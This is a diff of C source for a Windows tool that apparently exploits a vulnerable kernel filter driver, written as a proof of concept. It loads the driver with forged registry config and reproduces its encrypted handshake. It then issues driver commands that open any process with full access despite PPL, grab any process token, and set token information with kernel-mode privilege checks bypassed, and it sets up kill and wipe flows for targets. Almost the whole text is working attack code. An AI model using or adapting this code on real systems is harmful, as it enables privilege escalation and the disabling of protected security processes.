+                   (unsigned long)mbi.State, (unsigned long)mbi.Protect,
+                   (size_t)avail);
+    }
+    return 1;
+}
+
+/* ------------------------------------------------------- context building */
+
+struct ctx_opts {
+    uint32_t    tag;          /* u32 at offset 4 */
+    uint64_t    timestamp;    /* u64 at offset 8 */
+    uint64_t    image_hash;   /* u64 at offset 16 */
+    const char *key;          /* 1-byte-prefixed std::string */
+    int         with_header;  /* magic bit0: emit bitsery config header */
+};
+
+/* Returns bytes written, or 0 on overflow. */
+static size_t build_connect_ctx(uint8_t *buf, size_t cap, const struct ctx_opts *o)
+{
+    size_t keylen = strlen(o->key);
+    size_t need = 4 + 4 + 8 + 8 + 1 + keylen + (o->with_header ? 9 : 0);
+    size_t n = 0;
+    uint32_t magic = CONNECT_CTX_MAGIC | (o->with_header ? 1u : 0u);
+    uint64_t th = CONNECT_CTX_TYPEHASH;
+
+    if (keylen > 0xFF || need > cap) return 0;
+
+    memcpy(buf + n, &magic, 4); n += 4;
+
+    if (o->with_header) {
+        /* config byte: bits0-1 = 0 (no extra size field), bit2 = 1 (type hash
+         * follows), bits3-4 = 0 (default config) -- see
+         * Ac_Des_ConnectCtx_179E3152 @ 0x1400ADA90. */
+        buf[n++] = 0x04;
+        memcpy(buf + n, &th, 8); n += 8;
+    }
+
+    memcpy(buf + n, &o->tag, 4);        n += 4;
+    memcpy(buf + n, &o->timestamp, 8);  n += 8;
+    memcpy(buf + n, &o->image_hash, 8); n += 8;
+    buf[n++] = (uint8_t)keylen;
+    memcpy(buf + n, o->key, keylen);    n += keylen;
+
+    return n;
+}
+
+static uint64_t filetime_now(int local)
+{
+    FILETIME utc, loc;
+    ULARGE_INTEGER u;
+
+    GetSystemTimeAsFileTime(&utc);
+    if (local) {
+        /* user-mode counterpart of ExSystemTimeToLocalTime() */
+        if (!FileTimeToLocalFileTime(&utc, &loc))
+            loc = utc;
+    } else {
+        loc = utc;
+    }
+    u.LowPart  = loc.dwLowDateTime;
+    u.HighPart = loc.dwHighDateTime;
+    return u.QuadPart;
+}
+
+/* ============================================================ message layer
+ *
+ * Wire format (post-RC4 decryption; Ac_Port_DecryptAndEchoRequest @
+ * 0x1400B5480 decrypts in place, then Ac_Port_ProcessRequest @ 0x1400B9370
+ * dispatches):
+ *
+ *   envelope   magic 0xCCD82C12 : { u32 opcode; u64 timestamp; vector<u8> payload }
+ *     opcode 0 magic 0x472BD5FC : { u32 commandId; vector<u64> args }
+ *     opcode 1 magic 0x124982F6 : { bool isSet; bool value; u32 featureId }
+ *
+ * The envelope and inner messages use Bitsery serialisation:
+ *   - magic is 4 bytes LE, bit0 indicates optional config header (we leave
+ *     it clear = compact form).
+ *   - vector<T> is serialised as: u8 element_count, then element_count * sizeof(T)
+ *     raw bytes.
+ *
+ * The entire buffer (envelope included) is RC4-encrypted with the session key
+ * before being passed to FilterSendMessage.
+ *
+ * Constraints checked by the driver:
+ *   - InputBufferLength  >= 12
+ *   - OutputBufferLength >= 12
+ *   - InputBufferLength  <= OutputBufferLength
+ *   - envelope timestamp within 5s of
+ *     ExSystemTimeToLocalTime(KUSER_SHARED_DATA.SystemTime)
+ *
+ * The output buffer receives the decrypted plaintext as an echo/ack.
+ * Command results are NOT returned in the reply -- they are written
+ * directly into user-space via the pointers passed as arguments.
+ */
+
+/* -------------------------------------------------- command payload builder
+ *
+ * Builds the inner command blob: magic 0x472BD5FC + u32 commandId +
+ * vector<u64> args.  Returns bytes written, or 0 on overflow.
+ *
+ * Matches Ac_Des_Command_472BD5FC @ 0x1400AD360 (deserialisation side). */
+
+static size_t build_command_payload(uint8_t *buf, size_t cap,
+                                    uint32_t cmd_id,
+                                    const uint64_t *args, uint8_t nargs)
+{
+    size_t need = 4 + 4 + 1 + (size_t)nargs * 8;
+    size_t n = 0;
+    uint32_t magic = COMMAND_MAGIC;   /* bit0 clear = no config header */
+
+    if (need > cap) return 0;
+
+    memcpy(buf + n, &magic,  4); n += 4;
+    memcpy(buf + n, &cmd_id, 4); n += 4;
+    buf[n++] = nargs;                 /* vector<u64> length prefix (1 byte) */
+    if (nargs)
+        memcpy(buf + n, args, (size_t)nargs * 8);
+    n += (size_t)nargs * 8;
+    return n;
+}
+
+/* --------------------------------------------------------- envelope builder
+ *
+ * Wraps an inner payload (command or config) into the outer envelope:
+ *   magic 0xCCD82C12 | u32 opcode | u64 timestamp | vector<u8> payload
+ *
+ * Returns bytes written, or 0 on overflow.
+ * Matches Ac_Des_Envelope_CCD82C12 @ 0x1400AD7F0. */
+
+static size_t build_envelope(uint8_t *buf, size_t cap,
+                             uint32_t opcode, uint64_t timestamp,
+                             const uint8_t *payload, uint8_t payload_len)
+{
+    size_t need = 4 + 4 + 8 + 1 + (size_t)payload_len;
+    size_t n = 0;
+    uint32_t magic = ENVELOPE_MAGIC;  /* bit0 clear */
+
+    if (need > cap || need < 12) return 0;   /* driver requires >= 12 */
+
+    memcpy(buf + n, &magic,     4); n += 4;
+    memcpy(buf + n, &opcode,    4); n += 4;
+    memcpy(buf + n, &timestamp, 8); n += 8;
+    buf[n++] = payload_len;          /* vector<u8> length prefix */
+    if (payload_len)
+        memcpy(buf + n, payload, payload_len);
+    n += payload_len;
+    return n;
+}
+
+/* ----------------------------------------------------------- send_command()
+ *
+ * High-level: build a command, wrap it in an envelope, RC4-encrypt, and send
+ * it via FilterSendMessage.
+ *
+ * @param port         Handle from FilterConnectCommunicationPort.
+ * @param key_string   Session key: decimal ASCII of CRC32(connect key).
+ * @param cmd_id       Command index (0–47).
+ * @param args         Array of uint64_t arguments.
+ * @param nargs        Number of arguments.
+ * @param skew_ms      Timestamp bias in ms (same as connect --skew-ms).
+ * @param verbose      Print hex dumps.
+ *
+ * Returns the HRESULT from FilterSendMessage. */
+
+static HRESULT send_command(HANDLE port, const char *key_string,
+                            uint32_t cmd_id,
+                            const uint64_t *args, uint8_t nargs,
+                            unsigned skew_ms, int verbose)
+{
+    uint8_t inner[4 + 4 + 1 + MAX_CMD_ARGS * 8];
+    uint8_t wire[4 + 4 + 8 + 1 + sizeof(inner)];
+    uint8_t reply[sizeof(wire)];
+    DWORD   reply_len = 0;
+    size_t  inner_n, wire_n;
+    uint64_t ts;
+    HRESULT hr;
+
+    /* 1. Build the inner command payload */
+    inner_n = build_command_payload(inner, sizeof(inner), cmd_id, args, nargs);
+    if (!inner_n || inner_n > 255) {
+        printf("  [-] command payload build failed (nargs=%u too many?)\n",
+               (unsigned)nargs);
+        return E_INVALIDARG;
+    }
+
+    /* 2. Wrap in the outer envelope */
+    ts = filetime_now(1);   /* local time, as the driver expects */
+    ts -= (uint64_t)skew_ms * 10000ULL;
+    wire_n = build_envelope(wire, sizeof(wire), 0 /* opcode: command */,
+                            ts, inner, (uint8_t)inner_n);
+    if (!wire_n) {
+        printf("  [-] envelope build failed\n");
+        return E_INVALIDARG;
+    }
+
+    if (verbose) {
+        printf("  plaintext (%zu bytes):\n", wire_n);
+        hexdump(wire, wire_n);
+    }
+
+    /* 3. RC4-encrypt with the session key */
+    rc4_crypt_with_key_string(key_string, wire, wire_n);
+
+    if (verbose) {
+        printf("  ciphertext (%zu bytes):\n", wire_n);
+        hexdump(wire, wire_n);
+    }
+
+    /* 4. Send via FilterSendMessage.
+     *    The driver echoes the decrypted plaintext as the reply.
+     *    OutLen >= InLen is required. */
+    hr = FilterSendMessage(port, wire, (DWORD)wire_n,
+                           reply, (DWORD)sizeof(reply), &reply_len);
+
+    if (verbose) {
+        printf("  FilterSendMessage  hr=0x%08lX  reply_len=%lu\n",
+               (unsigned long)hr, (unsigned long)reply_len);
+        if (reply_len) {
+            printf("  reply (echoed plaintext, %lu bytes):\n",
+                   (unsigned long)reply_len);
+            hexdump(reply, reply_len);
+        }
+    }
+
+    return hr;
+}
+
+/* ---------------------------------------------- session key string builder
+ *
+ * Computes the RC4 session key string from the connect key: decimal ASCII
+ * representation of CRC32(key).  Matches Ac_MakeSessionKeyString @
+ * 0x1400ACE90. */
+
+static void make_session_key_string(const char *key, char *out, size_t cap)
+{
+    uint32_t crc = crc32_buf(key, strlen(key));
+    snprintf(out, cap, "%lu", (unsigned long)crc);
+}
+
+/* ======================================================= driver session API
+ *
+ * Abstractions on top of the raw message layer: connect to the driver port
+ * and invoke individual commands. */
+
+/* State for a live connection to the driver port. */
+struct driver_session {
+    HANDLE port;
+    char   key_string[32];   /* decimal ASCII of CRC32(connect key) */
+    unsigned skew_ms;
+};
+
+/* Options for the connect sequence (and everything built on it). */
+struct connect_opts {
+    const char *port;          /* NULL -> "\" + service */
+    const char *service;
+    const char *key;
+    uint32_t    tag;
+    int         with_header;
+    unsigned    skew_ms;
+    int         time_local;    /* 1 local, 0 utc, -1 try local then utc */
+    int         quiet_ctx;
+};
+
+/* Forward declaration -- defined in the 'connect' subcommand section. */
+static HRESULT try_connect(const struct connect_opts *o, uint64_t image_hash,
+                           int local, HANDLE *out_port);
+
+/* Forward declarations -- the wipe/kill flows are defined further down. */
+static DWORD resolve_target_pid(const char *target);
+static int   terminate_target(struct driver_session *sess, DWORD pid);
+
+/* ------------------------------------------------------------ do_connect()
+ *
+ * Full connect sequence reusable by any subcommand: enable SeDebugPrivilege,
+ * hash the own image, attempt local/utc handshake, and return a live session.
+ * The caller is responsible for closing sess->port. */
+
+static int do_connect(const struct connect_opts *o, struct driver_session *sess)
+{
+    uint8_t  *page = NULL;
+    uintptr_t base = 0;
+    DWORD     aoep = 0;
+    uint64_t  image_hash;
+    HRESULT   hr;
+
+    sess->port = INVALID_HANDLE_VALUE;
+    make_session_key_string(o->key, sess->key_string, sizeof(sess->key_string));
+    sess->skew_ms = o->skew_ms;
+
+    if (enable_privilege("SeDebugPrivilege"))
+        printf("  [+] SeDebugPrivilege enabled\n");
+    else
+        printf("  [!] SeDebugPrivilege NOT enabled -- expect 0xC0000061\n");
+
+    if (!own_entry_page(&page, &base, &aoep))
+        return 0;
+    image_hash = xxh64(page, ENTRY_HASH_LEN, 0);
+
+    printf("  own image: base=0x%016llX AOEP=0x%08lX  xxh64=0x%016llX\n",
+           (unsigned long long)base, (unsigned long)aoep,
+           (unsigned long long)image_hash);
+    printf("  RC4 session key = \"%s\"\n", sess->key_string);
+
+    if (o->time_local >= 0) {
+        hr = try_connect(o, image_hash, o->time_local, &sess->port);
+    } else {
+        hr = try_connect(o, image_hash, 1, &sess->port);
+        if (FAILED(hr)) {
+            int is_timeout =
+                ((hr & 0x10000000) && (DWORD)(hr & ~0x10000000) == 0xC00000B5) ||
+                (HRESULT_FACILITY(hr) == FACILITY_WIN32 &&
+                 (DWORD)(hr & 0xFFFF) == ERROR_SEM_TIMEOUT);
+            if (is_timeout) {
+                printf("  [*] 0xC00000B5 -- retrying with UTC\n");
+                hr = try_connect(o, image_hash, 0, &sess->port);
+            }
+        }
+    }
+
+    if (FAILED(hr))
+        return 0;
+
+    printf("  [+] connected, port = %p\n", sess->port);
+    return 1;
+}
+
+/* -------------------------------------------------------- ac_open_process()
+ *
+ * Use command 0 (Ac_Cmd00_OpenProcess @ 0x1400BCD30) to obtain a full-access
+ * user-mode handle to any process, bypassing SeAccessCheck and PPL.
+ *
+ * cmd 0 args:
+ *   [0] PHANDLE out      (ProbeForWrite 8)   -- driver writes the handle here
+ *   [1] DesiredAccess     (u32)
+ *   [2] flags -> OBJ_INHERIT (u32)           -- 0 = no inherit
+ *   [3] PID
+ *   [4] <- NTSTATUS out   (Ac_Args_WriteStatusAtIndex)
+ *
+ * The driver calls ObOpenObjectByPointer with AccessMode = KernelMode and
+ * WITHOUT OBJ_KERNEL_HANDLE, so the returned handle is placed directly in
+ * the caller's handle table and is usable from user mode.
+ *
+ * Returns the process HANDLE, or NULL on failure. */
+
+static HANDLE ac_open_process(struct driver_session *sess,
+                              DWORD pid, DWORD desired_access,
+                              int verbose)
+{
+    HANDLE   hproc   = NULL;
+    uint32_t status  = 0xFFFFFFFFu;
+    uint64_t args[5];
+    HRESULT  hr;
+
+    args[0] = (uint64_t)(uintptr_t)&hproc;
+    args[1] = (uint64_t)desired_access;
+    args[2] = 0;                        /* flags: no OBJ_INHERIT */
+    args[3] = (uint64_t)pid;
+    args[4] = (uint64_t)(uintptr_t)&status;
+
+    hr = send_command(sess->port, sess->key_string,
+                      0 /* cmd 0: OpenProcess */, args, 5,
+                      sess->skew_ms, verbose);
+
+    if (FAILED(hr)) {
+        printf("  [-] FilterSendMessage failed: hr=0x%08lX\n",
+               (unsigned long)hr);
+        return NULL;
+    }
+
+    if (status != 0) {
+        const char *n = ntstatus_name(status);
+        printf("  [-] cmd 0 (OpenProcess) NTSTATUS 0x%08lX%s%s\n",
+               (unsigned long)status, n ? "  " : "", n ? n : "");
+        return NULL;
+    }
+
+    if (verbose)
+        printf("  [+] cmd 0 -> handle %p for PID %lu\n",
+               hproc, (unsigned long)pid);
+    return hproc;
+}
+
+/* --------------------------------------------------- ac_open_process_token()
+ *
+ * Use command 2 (Ac_Cmd02_OpenProcessToken @ 0x1400BD0B0) to obtain the
+ * primary token of any process with an arbitrary desired access.
+ *
+ * cmd 2 args:
+ *   [0] process handle
+ *   [1] DesiredAccess     (u32)
+ *   [2] PHANDLE out       (ProbeForWrite 8)
+ *   [3] <- NTSTATUS out   (Ac_Args_WriteStatusAtIndex)
+ *
+ * The worker (sub_140050A00) does ObReferenceObjectByHandle(process,
+ * KernelMode) -> PsReferencePrimaryToken -> ObOpenObjectByPointer(token,
+ * HandleAttributes = 2 (OBJ_INHERIT, i.e. no OBJ_KERNEL_HANDLE),
+ * DesiredAccess, SeTokenObjectType, AccessMode = KernelMode).  So the token
+ * handle is created in the caller's handle table and is not subject to any
+ * access check. */
+
+static HANDLE ac_open_process_token(struct driver_session *sess, HANDLE hproc,
+                                    DWORD access, int verbose)
+{
+    HANDLE   htok   = NULL;
+    uint32_t status = 0xFFFFFFFFu;
+    uint64_t args[4];
+    HRESULT  hr;
+
+    args[0] = (uint64_t)(uintptr_t)hproc;
+    args[1] = (uint64_t)access;
+    args[2] = (uint64_t)(uintptr_t)&htok;
+    args[3] = (uint64_t)(uintptr_t)&status;
+
+    hr = send_command(sess->port, sess->key_string,
+                      2 /* cmd 2: OpenProcessToken */, args, 4,
+                      sess->skew_ms, verbose);
+
+    if (FAILED(hr)) {
+        printf("  [-] FilterSendMessage failed: hr=0x%08lX\n",
+               (unsigned long)hr);
+        return NULL;
+    }
+    if (status != 0) {
+        const char *n = ntstatus_name(status);
+        printf("  [-] cmd 2 (OpenProcessToken) NTSTATUS 0x%08lX%s%s\n",
+               (unsigned long)status, n ? "  " : "", n ? n : "");
+        return NULL;
+    }
+    if (verbose)
+        printf("  [+] cmd 2 -> token handle %p\n", htok);
+    return htok;
+}
+
+/* ------------------------------------------------------ ac_set_token_info()
+ *
+ * Command 23 (Ac_Cmd23_SetInformationToken @ 0x1400CE360).
+ *
+ * cmd 23 args:
+ *   [0] token handle
+ *   [1] TOKEN_INFORMATION_CLASS (u32)
+ *   [2] information buffer      (ProbeForRead unless NULL/length 0)
+ *   [3] length                  (u32)
+ *
+ * The worker (sub_140062700) is a bare ZwSetInformationToken pass-through and
+ * runs in a work item, i.e. with PreviousMode = KernelMode.  That is the whole
+ * point: the privilege checks in SepSetTokenInformation (SeTcbPrivilege for
+ * TokenSessionId, SeSecurityPrivilege/SeRestorePrivilege for TokenPrivileges,
+ * ...) are evaluated against KernelMode and pass for any token handle.
+ *
+ * There is no status-out slot for this command, so the handler's NTSTATUS only
+ * surfaces through the message result. */
+
+static HRESULT ac_set_token_info(struct driver_session *sess, HANDLE htok,
+                                 uint32_t klass, void *buf, uint32_t len,
+                                 int verbose)
+{
+    uint64_t args[4];
+
+    args[0] = (uint64_t)(uintptr_t)htok;
+    args[1] = (uint64_t)klass;
+    args[2] = (uint64_t)(uintptr_t)buf;
+    args[3] = (uint64_t)len;
+
+    return send_command(sess->port, sess->key_string,
+                        23 /* cmd 23: SetInformationToken */, args, 4,
+                        sess->skew_ms, verbose);
+}
+
+/* -------------------------------------------------------- find_pid_by_name()
+ *
+ * Resolve a process name (e.g. "notepad.exe") to its PID via
+ * CreateToolhelp32Snapshot.  Returns the first match, or 0 if not found. */
+
+static DWORD find_pid_by_name(const char *name)
+{
+    HANDLE snap;
+    PROCESSENTRY32 pe;
+    DWORD pid = 0;
+
+    snap = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0);
+    if (snap == INVALID_HANDLE_VALUE)
+        return 0;
+
+    pe.dwSize = sizeof(pe);
+    if (Process32First(snap, &pe)) {
+        do {
+            if (_stricmp(pe.szExeFile, name) == 0) {
+                pid = pe.th32ProcessID;
+                break;
+            }
+        } while (Process32Next(snap, &pe));
+    }
+    CloseHandle(snap);
+    return pid;
+}
+
+/* -------------------------------------------------------------- subcommand:
+ *                                                                   load    */
+
+static int reg_set_sz(HKEY k, const char *name, const char *val)
+{
+    LSTATUS s = RegSetValueExA(k, name, 0, REG_SZ, (const BYTE *)val,
+                               (DWORD)(strlen(val) + 1));
+    if (s != ERROR_SUCCESS)
+        printf("  [-] RegSetValueExA(%s) failed: %ld\n", name, (long)s);
+    return s == ERROR_SUCCESS;
+}
+
+static int reg_set_dw(HKEY k, const char *name, DWORD val)
+{
+    LSTATUS s = RegSetValueExA(k, name, 0, REG_DWORD, (const BYTE *)&val, sizeof(val));
+    if (s != ERROR_SUCCESS)
+        printf("  [-] RegSetValueExA(%s) failed: %ld\n", name, (long)s);
+    return s == ERROR_SUCCESS;
+}
+
+/* Must be REG_QWORD: sub_140238670 requires KEY_VALUE_PARTIAL_INFORMATION
+ * Type == 11 and DataLength >= 8. */
+static int reg_set_qw(HKEY k, const char *name, uint64_t val)
+{
+    LSTATUS s = RegSetValueExA(k, name, 0, REG_QWORD, (const BYTE *)&val, sizeof(val));
+    if (s != ERROR_SUCCESS)
+        printf("  [-] RegSetValueExA(%s) failed: %ld\n", name, (long)s);
+    return s == ERROR_SUCCESS;
+}
+
+/* XXH64(seed 0) over TimeDateStamp‖CheckSum‖SizeOfCode‖SizeOfImage, each a
+ * little-endian u32 at IMAGE_NT_HEADERS +0x08, +0x58, +0x1C, +0x50.  Read from
+ * the file on disk -- the loaded image's headers are a verbatim copy. */
+static int image_config_hash(const char *path, uint64_t *out_hash, int verbose)
+{
+    FILE *f = fopen(path, "rb");
+    uint8_t hdr[0x400];
+    size_t got;
+    uint32_t lfanew, tds, csum, soc, soi;
+    uint8_t blob[16];
+
+    if (!f) {
+        printf("  [-] cannot open %s\n", path);
+        return 0;
+    }
+    got = fread(hdr, 1, sizeof(hdr), f);
+    fclose(f);
+
+    if (got < 0x40 || hdr[0] != 'M' || hdr[1] != 'Z') {
+        printf("  [-] %s: not an MZ image\n", path);
+        return 0;
+    }
+    memcpy(&lfanew, hdr + 0x3C, 4);
+    if (lfanew + 0x5C > got) {
+        printf("  [-] %s: NT headers at 0x%lX out of range\n",
+               path, (unsigned long)lfanew);
+        return 0;
+    }
+    if (memcmp(hdr + lfanew, "PE\0\0", 4) != 0) {
+        printf("  [-] %s: bad PE signature\n", path);
+        return 0;
+    }
+
+    memcpy(&tds,  hdr + lfanew + 0x08, 4);
+    memcpy(&csum, hdr + lfanew + 0x58, 4);
+    memcpy(&soc,  hdr + lfanew + 0x1C, 4);
+    memcpy(&soi,  hdr + lfanew + 0x50, 4);
+
+    memcpy(blob +  0, &tds,  4);
+    memcpy(blob +  4, &csum, 4);
+    memcpy(blob +  8, &soc,  4);
+    memcpy(blob + 12, &soi,  4);
+
+    *out_hash = xxh64(blob, sizeof(blob), 0);
+
+    if (verbose) {
+        printf("  image hdr: TimeDateStamp=0x%08lX CheckSum=0x%08lX "
+               "SizeOfCode=0x%08lX SizeOfImage=0x%08lX\n",
+               (unsigned long)tds, (unsigned long)csum,
+               (unsigned long)soc, (unsigned long)soi);
+        printf("  config hash = 0x%016llX\n", (unsigned long long)*out_hash);
+    }
+    return 1;
+}
+
+/* The number the driver parses out of Altitude: strtoull of whatever follows
+ * the literal "389990.83".  Returns 0 if absent or zero (both rejected). */
+static uint64_t altitude_suffix_value(const char *altitude)
+{
+    const char *m = strstr(altitude, ALTITUDE_MAGIC);
+    if (!m) return 0;
+    return _strtoui64(m + strlen(ALTITUDE_MAGIC), NULL, 10);
+}
+
+static int write_filter_config(const char *service, const char *altitude,
+                               uint64_t cfg_hash)
+{
+    char path[512], inst_name[320], group[320];
+    HKEY k_svc = NULL, k_inst = NULL, k_one = NULL;
+    LSTATUS s;
+    uint64_t suffix, version;
+    int ok = 0;
+
+    suffix = altitude_suffix_value(altitude);
+    if (suffix == 0) {
+        printf("  [-] altitude \"%s\" has no non-zero number after \"%s\" "
+               "-- the driver will reject it (0xC21B0225/0xC2210225)\n",
+               altitude, ALTITUDE_MAGIC);
+        return 0;
+    }
+    version = cfg_hash ^ suffix;
+
+    /* Group must be exactly "FSFilter " + <ServiceName>. */
+    snprintf(group, sizeof(group), "%s%s", GROUP_PREFIX, service);
+    snprintf(inst_name, sizeof(inst_name), "%s Instance", service);
+
+    snprintf(path, sizeof(path), "SYSTEM\\CurrentControlSet\\Services\\%s", service);
+    s = RegOpenKeyExA(HKEY_LOCAL_MACHINE, path, 0, KEY_WRITE, &k_svc);
+    if (s != ERROR_SUCCESS) {
+        printf("  [-] RegOpenKeyExA(%s) failed: %ld\n", path, (long)s);
+        return 0;
+    }
+    if (!reg_set_sz(k_svc, "Group", group)) goto out;
+    printf("  [+] Group    = \"%s\"\n", group);
+
+    s = RegCreateKeyExA(k_svc, "Instances", 0, NULL, 0, KEY_WRITE, NULL, &k_inst, NULL);
+    if (s != ERROR_SUCCESS) {
+        printf("  [-] RegCreateKeyExA(Instances) failed: %ld\n", (long)s);
+        goto out;
+    }
+    if (!reg_set_sz(k_inst, "DefaultInstance", inst_name)) goto out;
+
+    s = RegCreateKeyExA(k_inst, inst_name, 0, NULL, 0, KEY_WRITE, NULL, &k_one, NULL);
+    if (s != ERROR_SUCCESS) {
+        printf("  [-] RegCreateKeyExA(%s) failed: %ld\n", inst_name, (long)s);
+        goto out;
+    }
+    if (!reg_set_sz(k_one, "Altitude", altitude)) goto out;
+    if (!reg_set_dw(k_one, "Flags", 0)) goto out;
+    if (!reg_set_qw(k_one, "Version", version)) goto out;
+
+    printf("  [+] Instances\\%s\n", inst_name);
+    printf("      Altitude = \"%s\"  (suffix %llu)\n",
+           altitude, (unsigned long long)suffix);
+    printf("      Version  = 0x%016llX  (REG_QWORD = hash ^ suffix)\n",
+           (unsigned long long)version);
+    ok = 1;
+
+out:
+    if (k_one)  RegCloseKey(k_one);
+    if (k_inst) RegCloseKey(k_inst);
+    if (k_svc)  RegCloseKey(k_svc);
+    return ok;
+}
+
+/* basename(dirname(path)) must be "drivers", case-insensitive. */
+static int parent_dir_is_drivers(const char *full, char *out_parent, size_t cap)
+{
+    char tmp[MAX_PATH];
+    char *p, *q;
+
+    snprintf(tmp, sizeof(tmp), "%s", full);
+    p = strrchr(tmp, '\\');
+    if (!p) p = strrchr(tmp, '/');
+    if (!p) return 0;
+    *p = 0;                      /* tmp = dirname */
+    q = strrchr(tmp, '\\');
+    if (!q) q = strrchr(tmp, '/');
+    q = q ? q + 1 : tmp;
+    if (out_parent) snprintf(out_parent, cap, "%s", q);
+    return _stricmp(q, "drivers") == 0;
+}
+
+struct load_opts {
+    const char *service;
+    const char *sys_path;
+    const char *dest;         /* explicit destination, or NULL */
+    const char *altitude;
+    int         no_copy;
+};
+
+static int cmd_load(const struct load_opts *o, char *module_out,
+                     size_t module_cap)
+{
+    SC_HANDLE scm = NULL, svc = NULL;
+    char src[MAX_PATH], dst[MAX_PATH], sysdir[MAX_PATH], parent[MAX_PATH];
+    LPWSTR wsvc = NULL;
+    uint64_t cfg_hash = 0;
+    HRESULT hr;
+    int rc = 1;
+
+    if (!o->sys_path) {
+        fprintf(stderr, "load: --sys <path-to-.sys> is required\n");
+        return 2;
+    }
+    if (!GetFullPathNameA(o->sys_path, sizeof(src), src, NULL)) {
+        fprintf(stderr, "load: GetFullPathNameA failed: %lu\n", GetLastError());
+        return 1;
+    }
+    if (GetFileAttributesA(src) == INVALID_FILE_ATTRIBUTES) {
+        fprintf(stderr, "load: image not found: %s\n", src);
+        return 1;
+    }
+
+    /* The driver demands that ImagePath's parent directory be named "drivers"
+     * (-> 0xC000008B otherwise), so stage the image into System32\drivers
+     * unless told not to. */
+    if (o->dest) {
+        if (!GetFullPathNameA(o->dest, sizeof(dst), dst, NULL)) {
+            fprintf(stderr, "load: GetFullPathNameA(dest) failed: %lu\n", GetLastError());
+            return 1;
+        }
+    } else if (o->no_copy) {
+        snprintf(dst, sizeof(dst), "%s", src);
+    } else {
+        int need;
+        if (!GetSystemDirectoryA(sysdir, sizeof(sysdir))) {
+            fprintf(stderr, "load: GetSystemDirectory failed: %lu\n", GetLastError());
+            return 1;
+        }
+        need = snprintf(dst, sizeof(dst), "%s\\drivers\\%s.sys", sysdir, o->service);
+        if (need < 0 || (size_t)need >= sizeof(dst)) {
+            fprintf(stderr, "load: destination path too long; use --dest\n");
+            return 1;
+        }
+    }
+
+    printf("[*] load\n");
+    printf("  service  : %s   (=> port name \"\\%s\")\n", o->service, o->service);
+    printf("  source   : %s\n", src);
+    printf("  ImagePath: %s\n", dst);
+
+    /* The driver registers under the image's own base name, so the default
+     * module lookup must follow what we staged, not the service name (which
+     * can be anything when --dest/--no-copy is used). */
+    if (module_out && module_cap) {
+        const char *base = strrchr(dst, '\\');
+        size_t      n;
+
+        base = base ? base + 1 : dst;
+        n = strlen(base);
+        if (n > 4 && _stricmp(base + n - 4, ".sys") == 0)
+            n -= 4;
+        if (n >= module_cap)
+            n = module_cap - 1;
+        memcpy(module_out, base, n);
+        module_out[n] = '\0';
+        printf("  module   : %s  (wipe default)\n", module_out);
+    }
+
+    if (_stricmp(src, dst) != 0) {
+        if (!CopyFileA(src, dst, FALSE)) {
+            printf("  [-] CopyFile -> %s failed: %lu (run elevated)\n",
+                   dst, GetLastError());
+            return 1;
+        }
+        printf("  [+] image staged (the original at --sys is kept; the staged\n"
+               "      copy is destroyed by the driver itself -- see below)\n");
+    } else {
+        printf("  [!] ImagePath == source.  The driver DELETES the file at its\n"
+               "      ImagePath during DriverEntry, so this will destroy your\n"
+               "      only copy of %s.\n"
+               "      Drop --no-copy/--dest and let it stage a throwaway copy.\n",
+               src);
+    }
+
+    if (!parent_dir_is_drivers(dst, parent, sizeof(parent))) {
+        printf("  [-] ImagePath's parent directory is \"%s\", not \"drivers\" --\n"
+               "      DriverEntry's config check will fail with 0xC000008B.\n",
+               parent);
+        return 1;
+    }
+
+    if (!image_config_hash(dst, &cfg_hash, 1))
+        return 1;
+
+    enable_privilege("SeLoadDriverPrivilege");
+
+    scm = OpenSCManagerA(NULL, NULL, SC_MANAGER_CREATE_SERVICE);
+    if (!scm) {
+        printf("  [-] OpenSCManager failed: %lu (run elevated)\n", GetLastError());
+        return 1;
+    }
+
+    svc = CreateServiceA(scm, o->service, o->service,
+                         SERVICE_ALL_ACCESS,
+                         SERVICE_FILE_SYSTEM_DRIVER,   /* minifilter */
+                         SERVICE_DEMAND_START,
+                         SERVICE_ERROR_NORMAL,
+                         dst, NULL, NULL, NULL, NULL, NULL);
+    if (svc) {
+        printf("  [+] service created\n");
+    } else if (GetLastError() == ERROR_SERVICE_EXISTS) {
+        printf("  [*] service already exists, updating image path\n");
+        svc = OpenServiceA(scm, o->service, SERVICE_ALL_ACCESS);
+        if (!svc) {
+            printf("  [-] OpenService failed: %lu\n", GetLastError());
+            goto out;
+        }
+        if (!ChangeServiceConfigA(svc, SERVICE_FILE_SYSTEM_DRIVER,
+                                  SERVICE_DEMAND_START, SERVICE_ERROR_NORMAL,
+                                  dst, NULL, NULL, NULL, NULL, NULL, NULL))
+            printf("  [-] ChangeServiceConfig failed: %lu\n", GetLastError());
+    } else {
+        printf("  [-] CreateService failed: %lu\n", GetLastError());
+        goto out;
+    }
+
+    if (!write_filter_config(o->service, o->altitude, cfg_hash))
+        goto out;
+
+    wsvc = to_wide(o->service);
+    if (!wsvc) goto out;
+
+    hr = FilterLoad(wsvc);
+    report_hresult("FilterLoad", hr);
+    if (hr == ERROR_FLT_INSTANCE_ALTITUDE_COLLISION)
+        printf("  [!] another filter instance is still attached at altitude\n"
+               "      %s.  Altitudes are unique per volume: unload that\n"
+               "      instance first (exit its PoC, then give the watchdog up\n"
+               "      to ~35 s), or pass a different one, e.g.\n"
+               "      --altitude " ALTITUDE_MAGIC "1234\n", o->altitude);
+
+    /* sub_14006B3B0 force-deletes its own ImagePath on EVERY exit path, success
+     * included (Ac_DeleteFileByName @ 0x14021D990: IO_IGNORE_SHARE_ACCESS_CHECK
+     * open, control-area backlink cleared, then ZwDeleteFile).  Whether the
+     * file is gone is therefore a reliable signal that the config check ran to
+     * the end rather than bailing out early. */
+    if (GetFileAttributesA(dst) == INVALID_FILE_ATTRIBUTES)
+        printf("  [*] ImagePath is gone -- the driver self-deleted it, so the\n"
+               "      config check reached its end (expected, on success and on\n"
+               "      most failures alike)\n");
+    else
+        printf("  [*] ImagePath still present -- the config check bailed out\n"
+               "      before the self-delete (ImagePath missing/empty, or the\n"
+               "      service key would not open)\n");
+
+    if (hr >= 0) {
+        printf("  [+] driver loaded; port should be at \"\\%s\"\n", o->service);
+        printf("      re-run `load` to re-stage the image before loading again\n");
+        rc = 0;
+    } else {
+        printf("  [!] if this is not one of the config-check statuses above, note\n"
+               "      that DriverEntry also calls Ac_SelfIntegrityCheck @\n"
+               "      0x140242520 and RtlFailFast(7) on failure -- a kernel\n"
+               "      debugger or VM may trip it.\n");
+    }
+
+out:
+    free(wsvc);
+    if (svc) CloseServiceHandle(svc);
+    if (scm) CloseServiceHandle(scm);
+    return rc;
